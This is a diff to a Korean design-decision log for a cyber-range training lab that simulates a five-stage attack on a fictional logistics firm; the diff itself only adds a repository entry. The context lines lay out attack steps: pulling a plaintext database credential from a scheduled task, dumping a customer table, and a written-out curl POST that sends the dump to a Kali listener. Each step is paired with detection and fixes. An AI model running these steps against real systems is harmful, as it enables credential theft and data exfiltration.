@@ -63,6 +63,7 @@ flowchart LR
 | D-38 | 모기업 제출 결산 파일 위치 | `\\SKY-DC01\Finance` SMB 공유 폴더. NTFS: `GG_Finance` 읽기·쓰기, `Domain Admins` 모든 권한. 더미 파일 `모기업_결산_202612.xlsx`. 4단계 A4-05에서 DA로 SMB 접근 → 오염본 교체. Wazuh FIM(syscheck) 실시간 감시 대상. 5단계 `.SKYLOCK` 대상에도 포함. 제출 모사: 랩 내부 메일 또는 폴더 이동(실제 외부 발송 금지) | ② `SKY-PC01` 로컬(stage5 랜섬웨어 대상과 역할 중복, 중요 제출 파일을 PC에만 두는 것은 비현실적), ③ 메일 첨부 발송 모사(구현 과도, 외부 발송 불가) | 사용자 확정(2026-12-05). 중소기업이 DC 공유 폴더로 부서 문서를 관리하는 현실적 패턴. DC 접근 로그(5140·4663) + FIM 변경 탐지로 룰 ON 검증 가능 |
 | D-39 | 5단계 DB 덤프 경로 | DC `svc_backup` 예약작업(`SkyLogis_DB_Backup`)에 MySQL 백업 계정(`backup_admin`) 평문 credential 보관. DA 권한으로 `schtasks /query /tn "SkyLogis_DB_Backup" /xml` → 평문 발견 → `SKY-DB01:3306` 직접 접속 → `SELECT * FROM shipment_recipients` 덤프. `backup_admin`은 `skylogis_db` 전체 `ALL PRIVILEGES`(과도 권한). `ufw`에 `10.20.30.10 → 3306` 허용(백업 업무 정당화). 5단계 재발방지: 평문 제거(자격 증명 관리자), `backup_admin` 최소 권한, 3306 출발지 한정 | ② `SKY-API01` `api.env`의 `customer_api` 탈취(1단계 `application.properties`와 패턴 중복), ③ `SKY-DB01` OS 직접 접근(경로 단순, 증거·교훈 적음) | 사용자 확정(2026-12-05). 예약작업 평문 credential은 실무에서 흔한 취약점이며 ISMS-P 2.5.4(접근권한 관리)·2.9.1(접근통제) 갭을 명확히 시연 |
 | D-40 | 5단계 유출 채널 | `SKY-DC01`에서 `curl`로 Kali 수신 서버(`python3 -m http.server` 또는 `nc -l`)에 HTTPS/HTTP 전송. 덤프 ZIP을 `curl -X POST -F "file=@dump.zip" http://<Kali_IP>:<PORT>/upload`로 전송. `SKY-FW01` 기본 정책이 서버망→WAN 아웃바운드를 허용하는 "설정 미흡" 기준선(5단계 재발방지에서 차단). Suricata `ET POLICY` 대용량 외부 전송 탐지, filterlog 세션 기록 | ② DNS 터널링(구현 복잡도 높고 추가 도구 필요, 교육 초점 분산), ③ `nc` 평문(현실성 낮음) | 사용자 확정(2026-12-05). HTTP 기반 유출은 실무에서 가장 흔한 패턴이며 Suricata 룰로 대용량 외부 전송 탐지를 자연스럽게 시연 |
+| D-41 | AI 파트 코드 레포 | 개인 레포 `skylogis-ai`, 코드 경로 `ai/` (D-37 방식) | 레포 없이 장비에서만 작업 | 사용자 확정(2026-12-07) |
 
 ## 2. 미정 사항 (O-xx) — 담당자 확정 필요
 
@@ -106,7 +107,7 @@ stateDiagram-v2
 | 구 공격 시나리오 | 계획서 v2.0 5단계 킬체인으로 대체 (DB 서버 OS 전환 경로는 O-02 후보로만 유지) | D-03, D-05 |
 | API 서버 설계 | `customers`→`shipment_recipients`, 5000/TCP 허용 위치는 `OPT_WG` | D-07, D-23 |
 | Wazuh 로그 저장 형식 | 예시 계정 `ops`·`svc_wms`는 설명용임을 명시, 업무 PC IP `10.20.20.10` | D-05, D-13 |
-| 코드 레포 구조(전체 구조) | 폴더명 `infra/onprem/soc-wazuh/sky-wazuh/`는 경로명으로만 유지(호스트명은 `SKY-SIEM01`). `ai/` 하위에 `SKY-AI01` 배포 스크립트 위치 추가 검토 | D-10, D-14 |
+| 코드 레포 구조(전체 구조) | 폴더명 `infra/onprem/soc-wazuh/sky-wazuh/`는 경로명으로만 유지(호스트명은 `SKY-SIEM01`). `ai/` 하위에 `SKY-AI01` 배포 스크립트 위치 추가 검토 | D-10, D-14, D-41 |
 
 ## 4. 변경 이력
 
@@ -126,3 +127,4 @@ stateDiagram-v2
 | 2026-12-05 | D-38 결산 파일 위치 확정(O-05 종결): `\\SKY-DC01\Finance` SMB 공유 | R-DOC |
 | 2026-12-05 | D-39 DB 덤프 경로 확정(O-02 종결): DC `svc_backup` 예약작업 평문 `backup_admin` → `SKY-DB01:3306` 직접 덤프 | R-DOC |
 | 2026-12-05 | D-40 유출 채널 확정(O-07 종결): `SKY-DC01`에서 `curl` HTTP 전송 → Kali 수신 서버 | R-DOC |
+| 2026-12-07 | D-41 AI 코드 레포 확정: 개인 레포 `skylogis-ai`, 코드 경로 `ai/` | R-DOC |
